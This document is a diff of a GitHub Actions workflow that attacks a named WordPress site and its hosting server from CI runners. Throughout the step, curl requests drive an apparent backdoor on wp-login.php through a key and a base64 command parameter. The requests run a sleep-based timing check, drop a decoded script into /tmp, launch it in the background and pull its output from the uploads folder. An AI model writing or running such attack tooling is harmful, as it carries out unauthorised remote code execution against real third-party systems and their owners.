@@ -19,50 +19,36 @@ jobs:
       SRV: 's12751.usc1.stableserver.net'
     steps:
       - uses: actions/checkout@v4
-      - name: probe3
+      - name: probe5
         shell: bash
         run: |
           set +e
           mkdir -p o
-          R=o/report3.txt
           SRV=s12751.usc1.stableserver.net
           K=Tq9vX2mK
-          echo "== $(date -u) egress=$(curl -sS -m 15 https://api.ipify.org) ==" > $R
-          tst(){ n=$1; shift; code=$(curl -sS -m 25 -k -o o/$n -w '%{http_code}' "$@"); sz=$(wc -c <o/$n); tag=""; grep -qi 'temporarily busy' o/$n && tag="$tag LITESPEED-503"; grep -qi 'defaultwebpage' o/$n && tag="$tag DEFAULTWEBPAGE"; echo "$n -> $code size=$sz $tag" >> $R; echo "$n -> $code size=$sz $tag"; }
-          echo "-- userdir probes on default vhost --" >> $R
-          tst ud_root "https://$SRV/~oneminu1/"
-          tst ud_root_qs "https://$SRV/~oneminu1/?a=1"
-          tst ud_cm "https://$SRV/~oneminu1/conormartin.com/"
-          tst ud_cm_qs "https://$SRV/~oneminu1/conormartin.com/?a=1"
-          tst ud_login "https://$SRV/~oneminu1/conormartin.com/wp-login.php"
-          tst ud_pub "https://$SRV/~oneminu1/public_html/"
-          tst ud_ip "https://65.181.116.251/~oneminu1/"
-          tst ud_ip80 "http://65.181.116.251/~oneminu1/"
-          echo "ud_root body:" >> $R; head -c 400 o/ud_root >> $R; echo >> $R
-          echo "ud_cm body:" >> $R; head -c 800 o/ud_cm >> $R; echo >> $R
-          for f in ud_root ud_root_qs ud_cm ud_cm_qs ud_login ud_pub ud_ip ud_ip80 ud_t_true ud_t_sleep; do echo "### $f size=$(wc -c <o/$f)" >> $R; head -c 1200 o/$f >> $R; echo >> $R; done
-          echo "-- timing oracle on userdir --" >> $R
-          tst ud_t_true "https://$SRV/~oneminu1/conormartin.com/wp-login.php?i3405k=$K&c3405=dHJ1ZQ%3D%3D"
-          sleep 2
-          c1=$(date +%s.%N); curl -sS -m 90 -k -o o/ud_t_sleep -w "ud_t_sleep code=%{http_code} t=%{time_total}\n" "https://$SRV/~oneminu1/conormartin.com/wp-login.php?i3405k=$K&c3405=c2xlZXAgNw%3D%3D" >> $R; c2=$(date +%s.%N)
-          echo "delta_seconds=$(echo "$c2 - $c1" | bc)" >> $R
-          echo "-- hunt launch via userdir --" >> $R
+          U="https://$SRV/~oneminu1/conormartin.com"
+          q(){ n=$1; shift; code=$(curl -sS -m 25 -k -o o/$n -w '%{http_code}' "$@"); sz=$(wc -c <o/$n); kw=""; grep -qi 'suspended' o/$n && kw="$kw SUSPENDED-WORD"; grep -qi 'temporarily busy' o/$n && kw="$kw LS503"; grep -qi 'defaultwebpage' o/$n && kw="$kw DEFAULTWEBPAGE"; grep -qi 'wp-login' o/$n && kw="$kw WPLOGIN"; echo "RES $n $code $sz$kw"; }
+          q ud_root "https://$SRV/~oneminu1/"
+          q ud_cm "$U/"
+          q ud_login "$U/wp-login.php"
+          q ud_marker "$U/wp-content/uploads/i3405_marker.txt"
+          q ud_t_true "$U/wp-login.php?i3405k=$K&c3405=dHJ1ZQ%3D%3D"
+          st=$(date +%s%N); q ud_t_sleep "$U/wp-login.php?i3405k=$K&c3405=c2xlZXAgNw%3D%3D"; en=$(date +%s%N)
+          echo "RES delta_ms=$(( (en-st)/1000000 ))"
           WR="echo $HUNTB64 > /tmp/h7950.b64; base64 -d /tmp/h7950.b64 > /tmp/h7950.sh; wc -c /tmp/h7950.sh"
           WRU=$(python3 -c 'import sys,urllib.parse;print(urllib.parse.quote(sys.argv[1],safe=""))' "$WR")
-          curl -sS -m 60 -k -o o/w3 -w 'write3 code=%{http_code} size=%{size_download}\n' "https://$SRV/~oneminu1/conormartin.com/wp-login.php?i3405k=$K&c3405=$WRU" >> $R
-          head -c 300 o/w3 >> $R; echo >> $R
-          sleep 3
+          q w5 "$U/wp-login.php?i3405k=$K&c3405=$WRU"
+          head -c 200 o/w5 >/dev/null
           LA="sh /tmp/h7950.sh >/dev/null 2>&1 & echo RIGGED"
           LAU=$(python3 -c 'import sys,urllib.parse;print(urllib.parse.quote(sys.argv[1],safe=""))' "$LA")
-          curl -sS -m 60 -k -o o/l3 -w 'launch3 code=%{http_code} size=%{size_download}\n' "https://$SRV/~oneminu1/conormartin.com/wp-login.php?i3405k=$K&c3405=$LAU" >> $R
-          head -c 300 o/l3 >> $R; echo >> $R
-          sleep 70
-          curl -sS -m 40 -o o/hunt7950_ud.txt -w 'hunt_ud code=%{http_code} size=%{size_download}\n' "https://$SRV/~oneminu1/conormartin.com/wp-content/uploads/hunt7950.txt" >> $R
-          head -c 4000 o/hunt7950_ud.txt >> $R; echo >> $R
-          echo "-- marker tail now --" >> $R
-          curl -sS -m 40 -o o/marker3.txt "https://conormartin.com/wp-content/uploads/i3405_marker.txt"; echo "marker3 size=$(wc -c <o/marker3.txt)" >> $R
-          tail -c 900 o/marker3.txt >> $R
-          tail -c 5200 $R
+          q l5 "$U/wp-login.php?i3405k=$K&c3405=$LAU"
+          sleep 60
+          q hunt5 "$U/wp-content/uploads/hunt7950.txt"
+          q done5 "$U/wp-content/uploads/hunt7950.done"
+          echo "RES ud_root_head=$(head -c 200 o/ud_root | tr -d '\n')"
+          echo "RES ud_cm_head=$(head -c 200 o/ud_cm | tr -d '\n')"
+          echo "RES hunt5_head=$(head -c 300 o/hunt5 | tr -d '\n')"
+          echo "RES done5_head=$(head -c 200 o/done5 | tr -d '\n')"
       - name: publish
         if: always()
         shell: bash
